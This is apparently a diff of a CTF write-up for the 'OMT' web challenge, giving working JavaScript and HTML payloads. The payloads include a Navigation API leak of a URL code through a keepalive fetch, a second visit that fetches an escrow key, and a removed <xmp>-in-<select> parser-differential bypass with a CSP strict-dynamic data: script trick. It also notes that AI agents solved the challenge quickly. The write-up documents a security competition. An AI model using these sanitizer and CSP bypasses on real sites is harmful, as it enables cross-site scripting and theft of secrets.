-      headers: {'x-csrf-token': t, 'x-desk-shift': new URL(url).searchParams.get('shift')}
-    }).then(r => r.json()).then(j =>
-      fetch('/api/notes/<drop>/comments', {
-        method: 'POST', keepalive: true,
-        headers: {'content-type': 'application/json', 'x-csrf-token': t},
-        body: JSON.stringify({text: j.key})
-      })
-    );
-  }
+  if (e.navigationType == 'traverse')
+    fetch(`/api/notes/${B}/comments`, {
+      method: 'POST', keepalive: true,
+      headers: { 'content-type': 'application/json', 'x-csrf-token': t },
+      body: JSON.stringify({ text: e.destination.url }),
+    });
 });
 navigation.traverseTo(navigation.entries()[1].key);
 ```
 
-`navigation.traverseTo(key)` fires a `navigate` event before anything unloads, and `destination.url` has the full URL including query string. The traversal is cross-document so `cancelable` is false and the page navigates away anyway. A `fetch` with `keepalive: true` goes out even as the page unloads.
+Entry 1 is always `/desk?shift=...` since 0 is `/login` and 2 is `/desk/<sid>`. Count from the front, coz depending on timing the refresh sometimes replaces the note's entry and sometimes adds a new one, so counting back from where you are breaks.
 
-The shift code rotates hourly. A second submission with the code baked into the payload fetches the escrow key and posts it as a comment on a drop note:
+You can't cancel a cross document traversal so the tab leaves right away, and you get exactly one `keepalive` request out while the page unloads. That's not enough to call escrow and then also post what it returns.
 
+And that's where the name comes from. The shift code is global and stays the same for an hour, so you leak it on the first visit, bake it into note B, submit again, and on the second visit the print page just does:
+
+```js
+fetch('/api/desk/escrow', { headers: { 'x-csrf-token': t, 'x-desk-shift': SHIFT } })
+  .then(r => r.json())
+  .then(j => /* post j.key as a comment on B */);
 ```
-nite{w41t_l3t5_d0_1t_0n3_m0r3_t1m3}
-```
 
-<img src="/assets/media/nitectf26/omt-flag-escrow.jpg" alt="Archive desk escrow key revealing the OMT flag" style="border:1px solid #ccc;max-width:100%;height:auto;display:block;margin:1.5em auto">
+and the key shows up in your comments. One more time :)
 
-<div style="aspect-ratio:680/760;max-width:680px;margin:1.5em auto">
-<object data="/assets/media/nitectf26/omt-bot-journey.svg" type="image/svg+xml" style="width:100%;height:100%;display:block"></object>
-</div>
+### the two minute solve
+
+The team that won the whole event solved OMT in under two minutes. Agents go brrrrrrrrrrrrrrrrrrrrr.
+
+Their script used `<xmp>` for the differential and `<script src='data:text/javascript;base64,...'>` instead of an inline script, the reparented script gets trusted by `strict-dynamic` either way. Everything after that was the same route, cookie toss, refresh bridge, two visits. Watching a challenge I added mid CTF go down that fast was a bit painful ngl but it was genuinely impressive.
 
 ---
 
-### Unintended solve
+## writeups you should read
 
-The first team to finish the whole event solved OMT in under two minutes. Agents go brrrrrrrrrrrrrrrrrrrrr.
+- [gokong on OLT](https://gokongggggggg.github.io/Portfolio/writeups/nitectf-olt.html), the `:8081` hostname trick and a really careful bit by bit oracle with popup reuse
+- [switch on OLT](https://switch-blog.vercel.app/blog/2), fill five sockets yourself and read one bit per load
+- [k0w4lzk1 on OMT](https://k0w4lzk1.is-cool.dev/blog/nitectf26), best explanation of the `PrepareScript` bypass I've seen and the dead ends in the streaming code
 
-Looking at the script they left behind, they found two alternative paths to the same primitives.
-
-**`<xmp>` differential.** The intended trigger was `<style>` as a raw-text element inside `<select>`. They used `<xmp>` instead. The structure is:
-
-```html
-<select><xmp><span title="</xmp></select>PAYLOAD"></select>
-```
-
-jsdom "in select" mode drops both `<xmp>` and `<span>`. Because the span tag is processed as one token (name=span, attribute title=`</xmp></select>PAYLOAD`), the entire gadget payload is absorbed into that attribute value. jsdom never sees it as DOM elements. The validator walks an empty `<select></select>` and passes the note.
-
-Chrome keeps `<xmp>` as a raw-text element. `</xmp>` terminates it. `</select>` ends the select. The parser drops into body context and the payload runs.
-
-**`data:` script src.** Instead of an inline script, the payload uses `<script src='data:text/javascript;base64,...'>`. The selectedcontent CSP bypass fires the same way and `'strict-dynamic'` trusts the re-inserted external script.
-
-Everything else follows the same chain: cookie toss from the render frame, meta refresh bridge through a third note, and the same two-round navigation traversal to leak the shift code and then call escrow.
-
-I thought I had tested for unintended paths but brain fog mid-CTF is real. Most teams who solved it went the intended route, which is what matters. The first team finishing the whole event in under two minutes on a challenge I added mid-CTF was a bit painful to see, but also genuinely impressive.
+Thanks to everyone who played and wrote these up.
